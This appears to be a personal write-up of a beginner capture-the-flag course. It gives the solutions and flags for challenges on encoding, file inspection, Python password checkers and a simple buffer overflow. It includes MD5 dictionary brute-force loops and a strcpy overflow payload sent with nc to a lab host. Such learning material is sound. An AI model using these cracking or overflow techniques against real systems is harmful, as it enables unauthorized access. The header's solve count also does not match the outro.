@@ -1,0 +1,749 @@
+---
+title: "The Beginner's Guide"
+description: "CyLab Security Academy Beginner's Guide to the Challenge Library: connection basics, encoding and number bases, searching and inspection, Python password cracking, and mixed challenges (24 solves)."
+date: "2026-12-14"
+difficulty: "Beginner"
+status: "completed"
+published: true
+---
+
+# PicoCTF: The Beginner's Guide
+
+> **Source:** [CyLab Security Academy](https://www.cylabacademy.net/)
+> **Guide:** [The Beginner's Guide to the Challenge Library](https://www.cylabacademy.net/)
+> **Repository:** [DDreamer01/picoCTF](https://github.com/DDreamer01/picoCTF)
+
+Personal notes for the academy beginner CTF. Commands are shown in `bash` blocks and program output in `text` blocks. Long terminal output is abbreviated with `...` where the omitted part is not needed to follow the solution.
+
+> **Note on ports:** Hosts and ports are assigned per instance and change between sessions. Commands below use `<assigned-port>` where relevant; substitute the port shown for your own instance.
+
+## Section 1: Connection Basics
+
+### Super SSH
+
+Using a Secure Shell (SSH) is going to be pretty important. Connect as `ctf-player` and read the flag.
+
+```bash
+ssh ctf-player@xebec.cylabacademy.net -p <assigned-port>
+```
+
+**Password:** `8d1db23b`
+
+If asked, accept the fingerprint with `yes`.
+
+```text
+Welcome ctf-player, here's your flag: academy{s3cur3_c0nn3ct10n_eb2040c5}
+```
+
+**Flag:** `academy{s3cur3_c0nn3ct10n_eb2040c5}`
+
+### Obedient Cat
+
+This file has a flag in plain sight (aka "in-the-clear") in a file named `flag`.
+
+```bash
+cat flag
+```
+
+```text
+academy{s4n1ty_v3r1f13d_517222d0}
+```
+
+**Flag:** `academy{s4n1ty_v3r1f13d_517222d0}`
+
+### What's a net cat?
+
+Using netcat (`nc`) is going to be pretty important. Connect to the service to get the flag.
+
+```bash
+nc xebec.cylabacademy.net <assigned-port> -v
+```
+
+```text
+... connection opened ...
+You're on your way to becoming the net cat master
+academy{nEtCat_Mast3ry_5af3704e}
+```
+
+**Flag:** `academy{nEtCat_Mast3ry_5af3704e}`
+
+## Section 2: Encoding and Number Bases
+
+### Mod 26
+
+Cryptography can be easy: do you know what ROT13 is? The ciphertext is in `values.txt`:
+
+```bash
+cat values.txt
+```
+
+```text
+npnqrzl{arkg_gvzr_V'yy_gel_2_ebhaqf_bs_ebg13_p2qo75po}
+```
+
+ROT13 can be applied with `tr`:
+
+```bash
+cat values.txt | tr 'A-Za-z' 'N-ZA-Mn-za-m'
+```
+
+```text
+academy{next_time_I'll_try_2_rounds_of_rot13_c2db75cb}
+```
+
+**Flag:** `academy{next_time_I'll_try_2_rounds_of_rot13_c2db75cb}`
+
+### Warmed Up
+
+What is `0x3D` (base 16) in decimal (base 10)?
+
+| Hexadecimal | Decimal |
+| ----------- | ------- |
+| `0x3D`      | `61`    |
+
+**Flag:** `academy{61}`
+
+### 2warm
+
+Can you convert the number 42 (base 10) to binary (base 2)?
+
+| Decimal | Binary     |
+| ------- | ---------- |
+| `42`    | `101010`   |
+
+**Flag:** `academy{101010}`
+
+### Bases
+
+What does `bDNhcm5fdGgzX3IwcDM1` mean? It has something to do with bases, namely Base64:
+
+```bash
+echo "bDNhcm5fdGgzX3IwcDM1" | base64 -d
+```
+
+```text
+l3arn_th3_r0p35
+```
+
+**Flag:** `academy{l3arn_th3_r0p35}`
+
+## Section 3: Searching and Inspection
+
+### Wave a flag
+
+Can you invoke help flags for a tool or binary? This program has extraordinarily helpful information.
+
+```bash
+file warm
+```
+
+```text
+warm: ELF 64-bit LSB pie executable, x86-64, dynamically linked, with debug_info, not stripped
+```
+
+```bash
+chmod +x warm
+./warm -h
+```
+
+```text
+Oh, help? I actually don't do much, but I do have this flag here: academy{b1scu1ts_4nd_gr4vy_f0ec5a4}
+```
+
+**Flag:** `academy{b1scu1ts_4nd_gr4vy_f0ec5a4}`
+
+### Tab, Tab, Attack
+
+Using tab completion in the terminal will add years to your life, especially when dealing with long, rambling directory structures and filenames.
+
+First, look inside the archive:
+
+```bash
+unzip -l Addadshashanammu.zip
+```
+
+```text
+Archive:  Addadshashanammu.zip
+...
+Addadshashanammu/Almurbalarammi/Ashalmimilkala/Assurnabitashpi/Maelkashishi/Onnissiralis/Ularradallaku/fang-of-haynekhtnamet
+...
+9 files
+```
+
+Extract it and navigate to the deeply nested directory (using Tab completion along the way):
+
+```bash
+unzip Addadshashanammu.zip
+cd Addadshashanammu/Almurbalarammi/Ashalmimilkala/Assurnabitashpi/Maelkashishi/Onnissiralis/Ularradallaku
+ls -l
+```
+
+```text
+-rwxr-xr-x 1 dreamer dreamer 15976 Dec  6 01:50 fang-of-haynekhtnamet
+-rw-r--r-- 1 dreamer dreamer    96 Dec  6 01:50 fang-of-haynekhtnamet.c
+```
+
+Run the binary:
+
+```bash
+./fang-of-haynekhtnamet
+```
+
+```text
+*ZAP!* academy{l3v3l_up!_t4k3_4_r35t!_e3808781}
+```
+
+**Flag:** `academy{l3v3l_up!_t4k3_4_r35t!_e3808781}`
+
+### Insp3ct0r
+
+Kishor Balan tipped us off that the following code may need inspection: [http://xebec.cylabacademy.net:30875](http://xebec.cylabacademy.net:30875)
+
+View the page source with `Ctrl + U`. The first part of the flag is in an HTML comment:
+
+<div className="max-w-[720px] mx-auto">
+
+![The Inspect Me page](/images/writeups/picoctf/pico-insp3ct0r-page.png)
+
+</div>
+
+<div className="max-w-[720px] mx-auto">
+
+![Page source showing the first third of the flag in an HTML comment](/images/writeups/picoctf/pico-insp3ct0r-html.png)
+
+</div>
+
+The second part is in `mycss.css`:
+
+<div className="max-w-[720px] mx-auto">
+
+![The stylesheet showing the second third of the flag](/images/writeups/picoctf/pico-insp3ct0r-css.png)
+
+</div>
+
+The third part is in `myjs.js`:
+
+<div className="max-w-[720px] mx-auto">
+
+![The JavaScript file showing the final third of the flag](/images/writeups/picoctf/pico-insp3ct0r-js.png)
+
+</div>
+
+Putting the parts together in order (HTML → CSS → JS):
+
+**Flag:** `academy{tru3_d3t3ct1ve_0r_ju5t_lucky?d04ce271}`
+
+### Strings it
+
+Can you find the flag in the file `strings` without running it? Use the `strings` command to extract readable text from the binary, then `grep` for the flag:
+
+```bash
+strings strings | grep academy
+```
+
+```text
+academy{5tRIng5_1T_257356cd}
+```
+
+**Flag:** `academy{5tRIng5_1T_257356cd}`
+
+### First Grep
+
+Can you find the flag in the file? This would be really tedious to look through manually. Something tells me there is a better way.
+
+```bash
+grep academy file
+```
+
+```text
+... lots of random noise ... academy{grep_is_good_to_find_things_d036a9ba} ... more noise ...
+```
+
+A cleaner extraction prints only the matching part with `-o` (and treats the file as text with `-a`):
+
+```bash
+grep -aoE 'academy\{[^}]+\}' file
+```
+
+```text
+academy{grep_is_good_to_find_things_d036a9ba}
+```
+
+**Flag:** `academy{grep_is_good_to_find_things_d036a9ba}`
+
+### Where are the robots
+
+Can you find the robots? Start at the challenge page:
+
+[http://chatelaine.cylabacademy.net:30163](http://chatelaine.cylabacademy.net:30163)
+
+<div className="max-w-[620px] mx-auto">
+
+![The challenge welcome page asking where the robots are](/images/writeups/picoctf/pico-robots-welcome.png)
+
+</div>
+
+Check `robots.txt`, which disallows a hidden page:
+
+[http://chatelaine.cylabacademy.net:30163/robots.txt](http://chatelaine.cylabacademy.net:30163/robots.txt)
+
+<div className="max-w-[620px] mx-auto">
+
+![robots.txt disallowing /4588b.html](/images/writeups/picoctf/pico-robots-txt.png)
+
+</div>
+
+Visit the disallowed page:
+
+[http://chatelaine.cylabacademy.net:30163/4588b.html](http://chatelaine.cylabacademy.net:30163/4588b.html)
+
+<div className="max-w-[620px] mx-auto">
+
+![The hidden page showing the flag](/images/writeups/picoctf/pico-robots-flag.png)
+
+</div>
+
+**Flag:** `academy{ca1cu1at1ng_Mach1n3s_4588b}`
+
+## Section 4: Python and Password Cracking
+
+### Python Wrangling
+
+Python scripts are invoked kind of like programs in the terminal. Can you run `ende.py` using `password.txt` to decrypt `flag.txt.en`?
+
+```bash
+python3 ende.py
+```
+
+```text
+Usage: ende.py (-e/-d) [file]
+```
+
+The relevant part of `ende.py` uses Fernet, with the password Base64-encoded as the key (`-e` encrypts, `-d` decrypts):
+
+```python
+elif sys.argv[1] == "-d":
+    if len(sys.argv) < 4:
+        sim_sala_bim = input("Please enter the password:")
+    else:
+        sim_sala_bim = sys.argv[3]
+
+    ssb_b64 = base64.b64encode(sim_sala_bim.encode())
+    c = Fernet(ssb_b64)
+
+    with open(sys.argv[2], "r") as f:
+        data = f.read()
+        data_c = c.decrypt(data.encode())
+        sys.stdout.buffer.write(data_c)
+```
+
+```bash
+cat password.txt
+```
+
+```text
+9d7a146d0a964263b56611bd7f378a5a
+```
+
+```bash
+python3 ende.py -d flag.txt.en
+# Please enter the password: (type the password above)
+```
+
+```text
+academy{4p0110_1n_7h3_h0us3_512c34be}
+```
+
+**Flag:** `academy{4p0110_1n_7h3_h0us3_512c34be}`
+
+### PW Crack 1
+
+Can you crack the password to get the flag? Download the password checker and you'll need the encrypted flag in the same directory too.
+
+Reading `level1.py` reveals the password is hardcoded in plaintext:
+
+```python
+def level_1_pw_check():
+    user_pw = input("Please enter correct password for flag: ")
+    if( user_pw == "8713"):
+        print("Welcome back... your flag, user:")
+        decryption = str_xor(flag_enc.decode(), user_pw)
+        print(decryption)
+        return
+```
+
+```bash
+python3 level1.py
+# Please enter correct password for flag: 8713
+```
+
+```text
+Welcome back... your flag, user:
+academy{545h_r1ng1ng_d218163c}
+```
+
+**Flag:** `academy{545h_r1ng1ng_d218163c}`
+
+### PW Crack 2
+
+Can you crack the password to get the flag? Download the password checker and you'll need the encrypted flag in the same directory too.
+
+In `level2.py`, the password is built from hex values with `chr()`:
+
+```python
+if( user_pw == chr(0x33) + chr(0x39) + chr(0x63) + chr(0x65) ):
+```
+
+The learning note from solving this: convert **each** hexadecimal value to its decimal code point, then to its ASCII character with `chr()`. Do not concatenate the numbers themselves.
+
+| Hex     | Decimal | `chr()` character |
+| ------- | ------- | ----------------- |
+| `0x33`  | `51`    | `3`               |
+| `0x39`  | `57`    | `9`               |
+| `0x63`  | `99`    | `c`               |
+| `0x65`  | `101`   | `e`               |
+
+```bash
+python3 level2.py
+# Please enter correct password for flag: 39ce
+```
+
+```text
+Welcome back... your flag, user:
+academy{tr45h_51ng1ng_82234aa4}
+```
+
+**Flag:** `academy{tr45h_51ng1ng_82234aa4}`
+
+### PW Crack 3
+
+Can you crack the password to get the flag? Download the password checker and you'll need the encrypted flag and the hash in the same directory too.
+
+There are 7 potential passwords, with 1 being correct. You can find these by examining the password checker script (`level3.py`), which MD5-hashes the entered password (converted to bytes first) and compares it against `level3.hash.bin`:
+
+```python
+def hash_pw(pw_str):
+    pw_bytes = bytearray()
+    pw_bytes.extend(pw_str.encode())
+    m = hashlib.md5()
+    m.update(pw_bytes)
+    return m.digest()
+```
+
+```python
+pos_pw_list = ["8799", "d3ab", "1ea2", "acaf", "2295", "a9de", "6f3d"]
+```
+
+Instead of guessing each one at the prompt, hash every candidate offline and compare against the target hash:
+
+```bash
+target=$(xxd -p -c 256 level3.hash.bin)
+for pw in 8799 d3ab 1ea2 acaf 2295 a9de 6f3d; do
+    h=$(printf %s "$pw" | md5sum | cut -d' ' -f1) # printf %s, not echo: no trailing newline!
+    [ "$h" = "$target" ] && echo "found: $pw"
+done
+```
+
+```bash
+./hash.sh
+```
+
+```text
+found: a9de
+```
+
+```bash
+python3 level3.py
+# Please enter correct password for flag: a9de
+```
+
+```text
+Welcome back... your flag, user:
+academy{m45h_fl1ng1ng_de530414}
+```
+
+**Flag:** `academy{m45h_fl1ng1ng_de530414}`
+
+### PW Crack 4
+
+Can you crack the password to get the flag? Download the password checker and you'll need the encrypted flag and the hash in the same directory too.
+
+There are 100 potential passwords, with only 1 being correct. You can find these by examining the password checker script (`level4.py`). The method is the same as PW Crack 3, just with a longer candidate list: the loop from `hash.sh` (candidate array loaded from `level4.py`):
+
+```bash
+#!/bin/bash
+
+target=$(xxd -p -c 256 level4.hash.bin)
+for pw in "${pos_pw_list[@]}"; do
+    h=$(printf %s "$pw" | md5sum | cut -d' ' -f1) # printf %s, not echo: no trailing newline!
+    [ "$h" = "$target" ] && echo "found: $pw"
+done
+```
+
+```bash
+./hash.sh
+```
+
+```text
+found: 507d
+```
+
+```bash
+python3 level4.py
+# Please enter correct password for flag: 507d
+```
+
+```text
+Welcome back... your flag, user:
+academy{fl45h_5pr1ng1ng_f8cf5d9c}
+```
+
+**Flag:** `academy{fl45h_5pr1ng1ng_f8cf5d9c}`
+
+### PW Crack 5
+
+Can you crack the password to get the flag? Download the password checker and you'll need the encrypted flag and the hash in the same directory too. Here's a dictionary with all possible passwords based on the password conventions we've seen so far.
+
+```bash
+wc -l dictionary.txt
+head dictionary.txt
+tail dictionary.txt
+```
+
+```text
+65536 dictionary.txt
+0000
+0001
+...
+0009
+...
+fff6
+fff7
+fff8
+fff9
+fffa
+fffb
+fffc
+fffd
+fffe
+ffff
+```
+
+`dictionary.txt` contains every 4-character hex password, `0000` through `ffff`. Replace the candidate array with a `while read` loop over the dictionary:
+
+```bash
+#!/bin/bash
+
+target=$(xxd -p -c 256 level5.hash.bin)
+while IFS= read -r pw || [ -n "$pw" ]; do
+    h=$(printf %s "$pw" | md5sum | cut -d' ' -f1) # printf %s, not echo: no trailing newline!
+    if [ "$h" = "$target" ]; then
+        echo "found: $pw"
+        break
+    fi
+done < dictionary.txt
+```
+
+This took approximately 3 minutes, since it spawns `md5sum` for every candidate.
+
+```bash
+./hash.sh
+```
+
+```text
+found: 9581
+```
+
+```bash
+python3 level5.py
+# Please enter correct password for flag: 9581
+```
+
+```text
+Welcome back... your flag, user:
+academy{h45h_sl1ng1ng_75da2576}
+```
+
+**Flag:** `academy{h45h_sl1ng1ng_75da2576}`
+
+## Section 5: Mixed Challenges
+
+### Enhance
+
+Look closely at the image: inspect its metadata and contents with `exiftool`, then examine the SVG text elements:
+
+```bash
+xdg-open drawing.flag.svg
+exiftool drawing.flag.svg
+```
+
+```text
+File Name         : drawing.flag.svg
+File Size         : 4.1 kB
+File Type         : SVG
+...
+```
+
+```bash
+cp drawing.flag.svg drawing.flag.xml
+cat drawing.flag.xml
+```
+
+```xml
+...
+<tspan ... id="tspan3748">a </tspan>
+<tspan ... id="tspan3754">c </tspan>
+<tspan ... id="tspan3756">a </tspan>
+<tspan ... id="tspan3758">d </tspan>
+<tspan ... id="tspan3760">e </tspan>
+<tspan ... id="tspan3762">m </tspan>
+<tspan ... id="tspan3764">y { 3 n h 4 n </tspan>
+<tspan ... id="tspan3752">c 3 d _ 0 0 1 f 8 0 5 9 }</tspan>
+...
+```
+
+The flag text is rendered at a tiny font size (around `0.0035px`) so it is easy to miss visually, but every character is present as separate `<tspan>` elements. Joining them in order gives:
+
+```text
+academy{3nh4nc3d_001f8059}
+```
+
+**Flag:** `academy{3nh4nc3d_001f8059}`
+
+### Big Zip
+
+Unzip this archive and find the flag.
+
+```bash
+unzip -l big-zip-files.zip
+```
+
+```text
+Archive:  big-zip-files.zip
+...
+740217                     9090 files
+```
+
+```bash
+unzip big-zip-files.zip
+cd big-zip-files
+grep -r academy ./
+```
+
+```text
+./folder_pmbymkjcya/folder_cawigcwvgv/folder_ltdayfmktr/folder_fnpfclfyee/whzxrpivpqld.txt:... Genes and brains and books encode academy{gr3p_15_m4g1c_ef8790dc}
+```
+
+**Flag:** `academy{gr3p_15_m4g1c_ef8790dc}`
+
+### Vault Door Training
+
+Your mission is to enter Dr. Evil's laboratory and retrieve the blueprints for his Doomsday Project. The laboratory is protected by locked vault doors, each requiring a password. Read the source code for the training vault, `VaultDoorTraining.java`, to figure out the password.
+
+```java
+import java.util.*;
+
+class VaultDoorTraining {
+    public static void main(String args[]) {
+        VaultDoorTraining vaultDoor = new VaultDoorTraining();
+        Scanner scanner = new Scanner(System.in);
+        System.out.print("Enter vault password: ");
+        String userInput = scanner.next();
+        String input = userInput.substring("academy{".length(), userInput.length() - 1);
+        if (vaultDoor.checkPassword(input)) {
+            System.out.println("Access granted.");
+        } else {
+            System.out.println("Access denied!");
+        }
+    }
+
+    // The password is below. Is it safe to put the password in the source code?
+    // What if somebody stole our source code? Then they would know what our
+    // password is. Hmm... I will think of some ways to improve the security
+    // on the other doors.
+    //
+    // -Minion #9567
+    public boolean checkPassword(String password) {
+        return password.equals("w4rm1ng_Up_w1tH_jAv4_1633b42d7f1");
+    }
+}
+```
+
+The password is hardcoded in `checkPassword()`. Since `main()` strips the flag prefix and closing brace before checking, the full flag is the entry:
+
+**Flag:** `academy{w4rm1ng_Up_w1tH_jAv4_1633b42d7f1}`
+
+### Keygen Me
+
+The trial checker in `keygenme-trial.py` derives the middle of the key from the SHA-256 hash of the username `b"ALI"`, picking hex characters at indices `[4, 5, 3, 6, 2, 7, 1, 8]`. Write a keygen based on the checker:
+
+```bash
+cat script.py
+```
+
+```python
+import hashlib
+
+def keygen(username):
+    digest = hashlib.sha256(username).hexdigest()
+    dynamic = ''.join(digest[i] for i in [4, 5, 3, 6, 2, 7, 1, 8])
+    return 'academy{1n_7h3_kk3y_of_' + dynamic + '}'
+
+print(keygen(b"ALI"))
+```
+
+```bash
+python3 script.py
+```
+
+```text
+academy{1n_7h3_kk3y_of_d65819fb}
+```
+
+**Flag:** `academy{1n_7h3_kk3y_of_d65819fb}`
+
+### Buffer Overflow
+
+Let's start off simple: can you overflow the correct buffer? The program is available to download, and you can view its source. Connect using:
+
+```bash
+nc xebec.cylabacademy.net <assigned-port>
+```
+
+> **Note:** This section was completed with AI assistance while learning buffer overflows.
+
+The program reads the flag into memory, installs a `SIGSEGV` handler that prints the flag, and then copies input into a 16-byte stack buffer with `strcpy()`:
+
+```c
+void sigsegv_handler(int sig) {
+  printf("%s\n", flag);
+  fflush(stdout);
+  exit(1);
+}
+
+void vuln(char *input){
+  char buf2[16];
+  strcpy(buf2, input);
+}
+```
+
+In the compiled binary, the saved return address is 28 bytes after the start of `buf2`, so the payload is 28 filler bytes plus the little-endian address `0xdeadbeef`. Returning to that invalid address crashes the program with `SIGSEGV`, and the handler prints the flag:
+
+```bash
+printf 'AAAAAAAAAAAAAAAAAAAAAAAAAAAA\357\276\255\336\n' | nc xebec.cylabacademy.net <assigned-port>
+```
+
+```text
+Input: academy{ov3rfl0ws_ar3nt_that_bad_d36dffe1}
+```
+
+**Flag:** `academy{ov3rfl0ws_ar3nt_that_bad_d36dffe1}`
+
+---
+
+## Outro
+
+All 28 modules in The Beginner's Guide to the Challenge Library are now complete.
+
+![CyLab Academy showing all modules completed](/images/writeups/picoctf/pico-completed.png)
+
